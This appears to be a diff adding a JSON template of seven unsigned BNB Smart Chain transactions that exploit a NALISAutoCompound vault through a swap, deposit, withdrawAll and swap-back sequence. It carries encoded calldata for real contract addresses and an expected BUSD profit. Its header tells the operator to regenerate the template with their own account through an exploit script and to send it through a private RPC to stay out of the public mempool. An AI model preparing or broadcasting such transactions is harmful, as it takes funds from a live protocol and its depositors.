@@ -1,0 +1,79 @@
+{
+  "note": "UNSIGNED transaction sequence template. Not signed. Placeholder attacker 0x...BEEF and pinned-fork amounts MUST be regenerated with your EOA via Exploit.s.sol (script reads live balances; withdrawAll avoids hardcoding shares). All txs must be sent as ordinary EOA txs because deposit/withdrawAll enforce tx.origin==msg.sender && !isContract(msg.sender). BSC chain uses legacy gas (type 0). Send via BSC private RPC (bloXroute Protect/48Club/PancakeSwap MEV Guard), not public mempool.",
+  "chainId": 56,
+  "placeholder_attacker": "0x000000000000000000000000000000000000BEEF",
+  "pinned_block": 140741893,
+  "expected_gross_busd_profit_wei": "181820618118821950",
+  "transactions": [
+    {
+      "step": "1 approve BUSD to ApeSwap router",
+      "from": "<YOUR_EOA>",
+      "to": "0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56",
+      "value": "0x0",
+      "data": "0x095ea7b3000000000000000000000000cf0febd3f17cef5b47b0cd257acf6025c5bff3b7ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gas": "<60000>",
+      "nonce": "<NONCE>",
+      "type": 0
+    },
+    {
+      "step": "2 swap 6.2 BUSD -> NALIS (amountOutMin 0; script uses router call with live quote)",
+      "from": "<YOUR_EOA>",
+      "to": "0xcF0feBd3f17CEf5b47b0cD257aCf6025c5BFf3b7",
+      "value": "0x0",
+      "data": "0x38ed1739000000000000000000000000000000000000000000000000560ad326a76c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000a0000000000000000000000000000000000000000000000000000000000000beefffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff0000000000000000000000000000000000000000000000000000000000000002000000000000000000000000e9e7cea3dedca5984780bafc599bd69add087d56000000000000000000000000b2ebaa0ad65e9c888008bf10646016f7fcdd73c3",
+      "gas": "<180000>",
+      "nonce": "<NONCE+1>",
+      "type": 0
+    },
+    {
+      "step": "3 approve NALIS to NALISAutoCompound",
+      "from": "<YOUR_EOA>",
+      "to": "0xB2EbAa0aD65e9c888008bF10646016f7FcDd73C3",
+      "value": "0x0",
+      "data": "0x095ea7b3000000000000000000000000f7fad1cd5744e0a4c041761a9fa81b1c6f81f6cdffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gas": "<60000>",
+      "nonce": "<NONCE+2>",
+      "type": 0
+    },
+    {
+      "step": "4 deposit NALIS into NALISAutoCompound (triggers MasterChef pending harvest; pinned fork output amount)",
+      "from": "<YOUR_EOA>",
+      "to": "0xF7FAd1cd5744e0a4c041761A9fa81b1C6F81F6Cd",
+      "value": "0x0",
+      "data": "0xb6b55f250000000000000000000000000000000000000000000007ab9cd0fb6a0560df11",
+      "gas": "<180000>",
+      "nonce": "<NONCE+3>",
+      "type": 0
+    },
+    {
+      "step": "5 withdrawAll() from NALISAutoCompound (notContract requires EOA tx.origin==msg.sender)",
+      "from": "<YOUR_EOA>",
+      "to": "0xF7FAd1cd5744e0a4c041761A9fa81b1C6F81F6Cd",
+      "value": "0x0",
+      "data": "0x853828b6",
+      "gas": "<200000>",
+      "nonce": "<NONCE+4>",
+      "type": 0
+    },
+    {
+      "step": "6 approve NALIS to ApeSwap router",
+      "from": "<YOUR_EOA>",
+      "to": "0xB2EbAa0aD65e9c888008bF10646016f7FcDd73C3",
+      "value": "0x0",
+      "data": "0x095ea7b3000000000000000000000000cf0febd3f17cef5b47b0cd257acf6025c5bff3b7ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gas": "<60000>",
+      "nonce": "<NONCE+5>",
+      "type": 0
+    },
+    {
+      "step": "7 swap all NALIS -> BUSD (minOut 6.36 BUSD; pinned fork output amount)",
+      "from": "<YOUR_EOA>",
+      "to": "0xcF0feBd3f17CEf5b47b0cD257aCf6025c5BFf3b7",
+      "value": "0x0",
+      "data": "0x38ed17390000000000000000000000000000000000000000000007ed9bf1b5d4cf81a67e0000000000000000000000000000000000000000000000005843424da37c000000000000000000000000000000000000000000000000000000000000000000a0000000000000000000000000000000000000000000000000000000000000beefffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff0000000000000000000000000000000000000000000000000000000000000002000000000000000000000000b2ebaa0ad65e9c888008bf10646016f7fcdd73c3000000000000000000000000e9e7cea3dedca5984780bafc599bd69add087d56",
+      "gas": "<180000>",
+      "nonce": "<NONCE+6>",
+      "type": 0
+    }
+  ]
+}
